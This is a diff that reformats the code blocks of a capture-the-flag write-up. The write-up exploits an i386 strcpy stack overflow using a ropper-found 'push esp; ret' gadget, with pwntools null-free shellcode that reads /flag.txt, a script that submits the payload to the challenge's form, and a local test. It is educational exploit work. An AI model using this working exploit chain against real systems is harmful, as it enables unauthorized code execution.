@@ -31,15 +31,14 @@ and the only unknown is where the stack is.
 
 ## The overflow
 
-<div class="code">
-  <div class="code-cap">processData, disassembly</div>
-<pre><code>  <span class="n">8049251</span>: push   DWORD PTR [ebp+<span class="n">0x8</span>]    <span class="c">// argv[1]</span>
-  <span class="n">804925a</span>: lea    eax,[ebp-<span class="n">0x10c</span>]        <span class="c">// 268-byte buffer</span>
-  <span class="n">804925b</span>: call   strcpy@plt             <span class="c">// no bounds check</span>
-  <span class="n">804928f</span>: mov    ebx,DWORD PTR [ebp-<span class="n">0x4</span>]
-  <span class="n">8049292</span>: leave
-  <span class="n">8049293</span>: ret</code></pre>
-</div>
+```asm title="processData, disassembly"
+  8049251: push   DWORD PTR [ebp+0x8]    // argv[1]
+  804925a: lea    eax,[ebp-0x10c]        // 268-byte buffer
+  804925b: call   strcpy@plt             // no bounds check
+  804928f: mov    ebx,DWORD PTR [ebp-0x4]
+  8049292: leave
+  8049293: ret
+```
 
 `strcpy` into a 268-byte buffer with no length check. Saved return address is at
 `buffer + 272` — 268 bytes of buffer, 4 bytes of saved `ebp`, then the return slot.
@@ -59,10 +58,9 @@ So the payload cannot contain the address of its own shellcode. What it can cont
 is a fixed address in the binary that computes that address at runtime. ropper finds
 one:
 
-<div class="code">
-  <div class="code-cap">$ ropper -f ./chall</div>
-<pre><code><span class="n">0x080490d7</span>: push esp; mov ebx, dword ptr [esp]; ret;</code></pre>
-</div>
+```asm title="$ ropper -f ./chall"
+0x080490d7: push esp; mov ebx, dword ptr [esp]; ret;
+```
 
 Walking it:
 
@@ -78,60 +76,56 @@ one thing that is always correct at runtime.
 
 The crash without it is informative:
 
-<div class="code">
-  <div class="code-cap">gdb — crash on the naive payload</div>
-<pre><code>  EBP  <span class="n">0x61616161</span> (<span class="s">'aaaa'</span>)
-  ESP  <span class="n">0xffffd24c</span> ◂— <span class="n">0x6768746a</span> (<span class="s">'jthg'</span>)
-  EIP  <span class="n">0x8049293</span> (processData+90) ◂— ret
-  ► <span class="n">0x8049293</span>    ret    &lt;<span class="n">0x6768746a</span>&gt;</code></pre>
-</div>
+```gdb title="gdb — crash on the naive payload"
+  EBP  0x61616161 ('aaaa')
+  ESP  0xffffd24c ◂— 0x6768746a ('jthg')
+  EIP  0x8049293 (processData+90) ◂— ret
+  ► 0x8049293    ret    <0x6768746a>
+```
 
 It tried to execute `0x6768746a` — the first four bytes of our shellcode read as an
 address. With the gadget, the same slot is a valid code pointer:
 
-<div class="code">
-  <div class="code-cap">gdb — with the gadget</div>
-<pre><code>  <span class="n">0x80490dc</span> &lt;_start+44&gt;  ret    &lt;<span class="n">0xffffd240</span>&gt;
+```gdb title="gdb — with the gadget"
+  0x80490dc <_start+44>  ret    <0xffffd240>
     ↓
-  <span class="n">0xffffd240</span>           push   <span class="n">0x74</span>
-  <span class="n">0xffffd242</span>           push   <span class="n">0x78742e67</span>
-  <span class="n">0xffffd247</span>           push   <span class="n">0x616c662f</span>    <span class="c">// "/flag.tx" + "t"</span></code></pre>
-</div>
+  0xffffd240           push   0x74
+  0xffffd242           push   0x78742e67
+  0xffffd247           push   0x616c662f    // "/flag.tx" + "t"
+```
 
 ## Building the shellcode
 
 Two constraints: i386, and null-free. `shellcraft` helps, and an `assert` catches the
 mistake before it reaches the server:
 
-<div class="code">
-  <div class="code-cap">generate + check</div>
-<pre><code><span class="k">from</span> pwn <span class="k">import</span> *
-context.arch = <span class="s">'i386'</span>
-<!-- -->
-shellcode = asm(shellcraft.i386.linux.cat(<span class="s">'/flag.txt'</span>))
-<span class="k">assert</span> <span class="s">b'\x00'</span> <span class="k">not</span> <span class="k">in</span> shellcode, <span class="s">"Shellcode contains null bytes!"</span>
-<!-- -->
-gadget = <span class="n">0x080490d7</span>      <span class="c"># push esp; mov ebx, [esp]; ret</span>
-payload = <span class="s">b'\x90'</span> * <span class="n">272</span> + p32(gadget) + shellcode
-print(payload.hex())</code></pre>
-</div>
+```python title="generate + check"
+from pwn import *
+context.arch = 'i386'
+
+shellcode = asm(shellcraft.i386.linux.cat('/flag.txt'))
+assert b'\x00' not in shellcode, "Shellcode contains null bytes!"
+
+gadget = 0x080490d7      # push esp; mov ebx, [esp]; ret
+payload = b'\x90' * 272 + p32(gadget) + shellcode
+print(payload.hex())
+```
 
 `0x080490d7` packs as `\xd7\x90\x04\x08` — no nulls, which is why the gadget is
 usable as a return address at all. A gadget at, say, `0x08040011` would not be.
 
 For the remote, the hex goes into the form field:
 
-<div class="code">
-  <div class="code-cap">remote submission</div>
-<pre><code><span class="k">import</span> requests
-<!-- -->
-URL = <span class="s">"http://&lt;host&gt;:&lt;port&gt;/"</span>
-r = requests.post(URL, data={<span class="s">'hex_value'</span>: payload.hex()})
-<span class="k">if</span> <span class="s">"Stdout"</span> <span class="k">in</span> r.text:
-    start = r.text.find(<span class="s">"Stdout"</span>)
-    end = r.text.find(<span class="s">"&lt;/pre&gt;"</span>, start)
-    print(r.text[start:end])</code></pre>
-</div>
+```python title="remote submission"
+import requests
+
+URL = "http://<host>:<port>/"
+r = requests.post(URL, data={'hex_value': payload.hex()})
+if "Stdout" in r.text:
+    start = r.text.find("Stdout")
+    end = r.text.find("</pre>", start)
+    print(r.text[start:end])
+```
 
 The Flask app runs the binary with a 5-second `subprocess.run` and renders stdout,
 so the flag comes back in the HTML.
@@ -141,30 +135,28 @@ so the flag comes back in the HTML.
 Same payload, different target file, to prove the chain works before pointing it at
 the service:
 
-<div class="code">
-  <div class="code-cap">local check</div>
-<pre><code><span class="k">from</span> pwn <span class="k">import</span> *
-context.arch = <span class="s">'i386'</span>
-context.log_level = <span class="s">'error'</span>
-<!-- -->
-sc = asm(shellcraft.i386.linux.cat(<span class="s">'/tmp/proof.txt'</span>))
-<span class="k">assert</span> <span class="s">b'\x00'</span> <span class="k">not</span> <span class="k">in</span> sc
-<!-- -->
-payload = <span class="s">b'A'</span> * <span class="n">272</span> + p32(<span class="n">0x080490d7</span>) + sc
-io = process([<span class="s">'./chall'</span>, payload])
-out = io.recvall(timeout=<span class="n">4</span>)
-<span class="k">print</span>(<span class="s">b'MARKER-OK'</span> <span class="k">in</span> out)</code></pre>
-</div>
+```python title="local check"
+from pwn import *
+context.arch = 'i386'
+context.log_level = 'error'
+
+sc = asm(shellcraft.i386.linux.cat('/tmp/proof.txt'))
+assert b'\x00' not in sc
+
+payload = b'A' * 272 + p32(0x080490d7) + sc
+io = process(['./chall', payload])
+out = io.recvall(timeout=4)
+print(b'MARKER-OK' in out)
+```
 
 Output, with the marker read from the file:
 
-<div class="code">
-  <div class="code-cap">result</div>
-<pre><code>Processing data...
-Data processed: AAAAA...<span class="c">[272 bytes]</span>...
+```text title="result"
+Processing data...
+Data processed: AAAAA...[272 bytes]...
 Failed to open log file.
-<span class="c">MARKER-OK</span></code></pre>
-</div>
+MARKER-OK
+```
 
 The `Failed to open log file.` line is from `logMessage` and is harmless — it runs
 after `strcpy` but before the return, so it does not interfere with the pivot.
